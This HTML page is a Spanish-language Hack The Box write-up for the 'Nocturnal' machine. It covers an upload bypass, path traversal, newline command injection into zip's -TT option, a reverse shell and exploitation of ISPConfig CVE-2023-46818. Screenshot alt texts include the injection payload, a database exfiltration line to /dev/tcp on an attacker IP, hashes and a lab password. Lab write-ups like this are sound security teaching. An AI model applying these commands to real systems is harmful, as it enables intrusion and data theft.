@@ -1,0 +1,175 @@
+<!doctype html>
+<html lang="es">
+<head><base href="../../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Nocturnal - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Nocturnal, an easy Hack The Box machine: file-upload tricks, an ODT leaking credentials, a blacklist bypass into RCE, and ISPConfig CVE-2023-46818.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="es" data-original-language="es">
+    <a class="back" href="writeups/">Writeups</a>
+    
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Nocturnal</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2025-04-25">abril 25, 2025</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>15 min de lectura</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty easy">Easy</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Linux</span>
+                <span class="writeup-tag">File Upload</span>
+                <span class="writeup-tag">LFI</span>
+                <span class="writeup-tag">Source Review</span>
+                <span class="writeup-tag">Command Injection</span>
+                <span class="writeup-tag">ISPConfig</span>
+                <span class="writeup-tag">Privilege Escalation</span>
+              </div>
+            </div>
+
+            <img src="assets/images/writeups/nocturnal/nocturnal.png" alt="Nocturnal" class="machine-logo" />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+<h2 id="recon">Reconocimiento</h2>
+<p>Nocturnal expone SSH y una web:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/01.png" alt="Starting Nmap 7.94SVN ( https://nmap.org ) at 2025-04-25 15:06 EDT" width="1051" height="451" loading="lazy" decoding="async"></figure>
+<p>El sitio es un portal para compartir archivos en <code>nocturnal.htb</code>, servido por nginx:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/02.png" alt="http://10.10.11.64 302 Found CountryRESERVEDZZ, HTTPServerUbuntu Linuxnginx/1.18." width="1886" height="186" loading="lazy" decoding="async"></figure>
+<p>nginx 1.18.0 es antiguo y tiene CVEs públicos, pero son corrupciones de memoria en HTTP/2 y el resolver. No son el camino aquí, así que los apuntamos y seguimos:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/03.png" alt="2. CVE-2021-3618: A vulnerability in the NGINX resolver, allowing remote attackers to caus" width="952" height="467" loading="lazy" decoding="async"></figure>
+<p>Antes de nada necesitamos cuenta, así que nos registramos:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/04.png" alt="8 Import bookmarks... (JParrot 05  Hack The Box J OSINT Services JVuln DB  Privacy and" width="1510" height="704" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/09.png" alt="Already have an account? Login here" width="894" height="468" loading="lazy" decoding="async"></figure>
+
+<h2 id="uploads">Subidas, enumeración de usuarios y LFI</h2>
+<p>Dentro, el panel ofrece subir archivos y lista los nuestros:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/05.png" alt="DS JHack The Box J OSINT Services JVuln DB  Privacy and Security JLeaming Resources" width="1214" height="846" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/06.png" alt="Capture 6" width="803" height="178" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/07.png" alt="Capture 7" width="803" height="178" loading="lazy" decoding="async"></figure>
+<p><code>/backups/</code> existe pero está prohibido:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/08.png" alt="-8 Import bookmarks... JParrot 05  Hack The Box J OSINT Services 3JVuln DB" width="630" height="197" loading="lazy" decoding="async"></figure>
+<p>La subida solo acepta documentos de oficina, y lo dice al probar un <code>.txt</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/10.png" alt="-8 Import bookmarks... JParrot 0S5  Hack The Box 3 OSINT Services JVuln DB J Privacy" width="1456" height="642" loading="lazy" decoding="async"></figure>
+<p>Fíjate en lo que no hace: no comprueba el MIME. Basta cambiar la extensión a <code>.pdf</code> para colar un texto:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/11.png" alt="forn-data; name=fileToUpload; filenam" width="1277" height="277" loading="lazy" decoding="async"></figure>
+<p>Los archivos se sirven por <code>view.php?username=...&amp;file=...</code>. Eso nos da dos cosas. Primero, un oráculo fiable de usuarios: uno desconocido dice "User not found", uno conocido solo dice que el archivo no existe.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/12.png" alt="a href=view. php7usernane=supportsfile-hola.pdf" width="559" height="134" loading="lazy" decoding="async"></figure>
+<p>Segundo, el nombre entra directo en una ruta. El traversal funciona, pero la app exige que acabe en <code>.pdf</code>, así que el payload conserva ese sufijo:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/13.png" alt=". JPammot 0S JHack The Box J OSINT Services JVuln DB J Privacy and Security JLearnin" width="1246" height="628" loading="lazy" decoding="async"></figure>
+<p>Así confirmamos qué usuarios existen, como <code>amanda</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/14.png" alt="3Parrot 05 JHack The Box JOSINT Services (JVuln DB J Privacy and Security JLearning" width="1223" height="632" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/17.png" alt="8 Import bookmarks... (JParrot 05  Hack The Box J OSINT Services JVuln DB  Privacy an" width="944" height="504" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/18.png" alt="8 Import bookmarks... (JParrot 05  Hack The Box J OSINT Services JVuln DB (3 Privacy an" width="858" height="660" loading="lazy" decoding="async"></figure>
+<p>También fuzzeamos directorios y probamos el clásico "documento con un PHP dentro", metiendo un <code>shell.php</code> en un <code>.docx</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/15.png" alt="gobuster dir -u http://nocturnal.htb/ -w /usr/share/SecLists/Discovery/Web-Content/direc" width="1495" height="920" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/16.png" alt="@) Ewlordvortex/Academia/maquinas/maquina/content  &amp; D v" width="744" height="186" loading="lazy" decoding="async"></figure>
+
+<h2 id="odt">Credenciales en un ODT</h2>
+<p>Uno de los documentos compartidos es un <code>.odt</code>, que también es un ZIP de XML. Lo descargamos, lo extraemos y leemos <code>content.xml</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/19.png" alt="creating: Configurations2/images/Bitmaps/" width="862" height="504" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/20.png" alt="xmllint conten ~format  cat -1 xml" width="476" height="42" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/21.png" alt="text:sequence-decl text:display-outline-leve" width="1344" height="322" loading="lazy" decoding="async"></figure>
+<p>Dentro hay credenciales de una cuenta con permisos de admin. Entramos y el panel nos saluda como administrator:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/22.png" alt="Go to Admin Panel" width="914" height="750" loading="lazy" decoding="async"></figure>
+
+<h2 id="source">El panel de admin filtra el código</h2>
+<p>La página de admin lista los PHP de la aplicación, y la función de backup es la interesante:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/23.png" alt="-8 Import bookmarks... JParrot 0S5  Hack The Box 3 OSINT Services JVuln DB J Privacy" width="1565" height="985" loading="lazy" decoding="async"></figure>
+<p>Recibe una contraseña, la pasa por <code>cleanEntry</code> y luego llama al binario <code>zip</code> del sistema.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/24.png" alt="$password = cleanEntry($_POST&#x27;password&#x27;);" width="1043" height="772" loading="lazy" decoding="async"></figure>
+<p><code>cleanEntry</code> elimina una lista negra de caracteres (espacios, <code>;</code>, <code>&amp;</code>, <code>$</code>, comillas...). Las listas negras sobre argumentos de shell son una bandera roja, porque <code>zip</code> tiene opciones que ejecutan comandos:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/25.png" alt="$blacklist_chars = &#x27;;&#x27;, &#x27;&amp;&#x27;, &#x27;&#x27;, &#x27;$&#x27;, &#x27; &#x27;, &#x27;," width="775" height="258" loading="lazy" decoding="async"></figure>
+<p>En concreto, <code>zip -T -TT 'sh #'</code> hace que zip pruebe el archivo y ejecute <code>sh</code> como programa de prueba. Si nuestra entrada llega a ese argumento, tenemos ejecución de código:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/26.png" alt="zip $TF /etc/hosts -T -TT &#x27;sh #&#x27;" width="424" height="144" loading="lazy" decoding="async"></figure>
+<p>Sondeamos la petición y observamos qué hace el filtro con nuestros caracteres:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/27.png" alt="o TEgSEEE s SeEEEa T EREES ." width="1445" height="346" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/28.png" alt="Upgrade-Insecure-Requests: 1" width="1496" height="372" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/29.png" alt="RIS eEET e EL RS EREREES e &amp;" width="1477" height="333" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/30.png" alt="-  sec-Grt. 1" width="1508" height="349" loading="lazy" decoding="async"></figure>
+
+<h2 id="rce">Burlar la lista negra</h2>
+<p>El filtro bloquea espacios pero no saltos de línea, y un salto de línea es un separador de argumentos perfectamente válido al interpolar en un comando. Enviar <code>%0a</code> en la contraseña parte nuestro payload en un comando nuevo:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/33.png" alt="14" width="1501" height="372" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/34.png" alt="password=hol%0abash@9code1%0a fin&#x27;&amp;backup=" width="881" height="101" loading="lazy" decoding="async"></figure>
+<p>Verificamos la ejecución con un ping y vemos llegar los paquetes:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/31.png" alt="18:09:11.246071 IP 10.10.11.64  10.10.14.246: ICMP echo request, id 1, seq 1, length 64" width="967" height="189" loading="lazy" decoding="async"></figure>
+<p>Luego servimos un payload y lo convertimos en reverse shell:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/32.png" alt="Serving HTTP on 0.0.0.0 port 8@ (http://0.0.0.0:80/) ..." width="700" height="274" loading="lazy" decoding="async"></figure>
+<p>Y caemos como <code>www-data</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/35.png" alt="bash: cannot set terminal process group (886): Inappropriate ioctl for device" width="844" height="186" loading="lazy" decoding="async"></figure>
+
+<h2 id="pivot">De www-data a tobias</h2>
+<p>El directorio de la app guarda una base SQLite. Incluso podemos exfiltrarla por una conexión TCP cruda:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/36.png" alt="-rw-rw-r-- 1 www-data www-data 20480 Apr 25 22:17 nocturnal _database.db" width="794" height="189" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/37.png" alt="www-data@nocturnal :~/nocturnal_database$ cat  nocturnal_database.db  /dev/tcp/10.10.14." width="1026" height="614" loading="lazy" decoding="async"></figure>
+<p>Abrirla localmente muestra la tabla de usuarios con hashes MD5:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/38.png" alt="main: /home/lordvortex/Academia/maquinas/maquina/content/database.db r/w" width="793" height="206" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/39.png" alt="2 amanda  df8b20aa0c935023f99ea58358fb63c4" width="546" height="263" loading="lazy" decoding="async"></figure>
+<p>Son MD5 sin sal, así que caen rápido contra un servicio de lookup:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/41.png" alt="55c82blccd55ab219b3b109b07d5061d" width="1347" height="515" loading="lazy" decoding="async"></figure>
+<p>Uno es de tobias, y podemos entrar por SSH:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/40.png" alt="drwxr-x--x 5 tobias tobias 4096 Oct 19 2024 tobias" width="682" height="224" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/42.png" alt="tobias@nocturnal:~$" width="572" height="242" loading="lazy" decoding="async"></figure>
+<p>Ese primer hash resulta ser también la contraseña de admin de ISPConfig, que nos hará falta enseguida.</p>
+
+<h2 id="ispconfig">ISPConfig y CVE-2023-46818</h2>
+<p>Como tobias miramos los sockets en escucha. Tres están solo en localhost: MySQL, un puerto de correo y <code>8080</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/43.png" alt="Recv-Q Send-Q Local Address:Port" width="793" height="312" loading="lazy" decoding="async"></figure>
+<p>El 8080 es ISPConfig, un panel de hosting:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/44.png" alt="Services And Functions - Manage one or more servers from one control panel. - Single serve" width="1147" height="460" loading="lazy" decoding="async"></figure>
+<p>Lo reenviamos por SSH para alcanzarlo desde nuestra máquina:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/45.png" alt="Welcome to Ubuntu 20.04.6 LTS (GNU/Linux 5.4.0-212-generic x86_64)" width="1214" height="784" loading="lazy" decoding="async"></figure>
+<p>Y entramos al panel:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/46.png" alt="3Parrot 05 JHack The Box JOSINT Services (JVuln DB J Privacy and Security JLearning" width="1266" height="780" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/47.png" alt="19" width="764" height="132" loading="lazy" decoding="async"></figure>
+<p>ISPConfig de esa época es vulnerable a <strong>CVE-2023-46818</strong>, una inyección de comandos autenticada en el editor de archivos de idioma. Le pasamos las credenciales de admin y nos da shell como el usuario web del panel:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nocturnal/48.png" alt="+ Logging in with username ‘&#x27;admin&#x27; and password &#x27;slowmotionapocalypse" width="786" height="379" loading="lazy" decoding="async"></figure>
+<p>Desde ahí queda la escalada local habitual hasta root.</p>
+
+        </div>
+  </article>
+</body>
+</html>
